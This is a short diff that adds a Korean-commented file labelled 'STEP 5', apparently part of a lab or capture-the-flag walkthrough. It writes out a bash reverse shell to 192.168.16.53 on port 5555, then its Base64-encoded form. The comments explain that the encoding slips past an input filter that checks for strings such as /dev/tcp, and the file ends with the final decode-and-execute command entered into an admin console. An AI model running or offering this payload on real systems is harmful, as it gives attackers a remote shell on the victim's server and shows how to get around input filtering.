@@ -1,0 +1,10 @@
+# STEP 5 — 입력 필터 우회용 리버스 셸 Base64 페이로드
+
+# 원본 리버스 셸 명령
+bash -i >& /dev/tcp/192.168.16.53/5555 0>&1
+
+# Base64 인코딩 (필터는 /dev/tcp 등 "글자"를 검사하므로 인코딩하면 통과)
+YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTIuMTY4LjE2LjUzLzU1NTUgMD4mMQ==
+
+# 관리자 명령창에 넣은 최종 명령 (서버 내부에서 디코딩→실행)
+echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTIuMTY4LjE2LjUzLzU1NTUgMD4mMQ== | base64 -d | bash
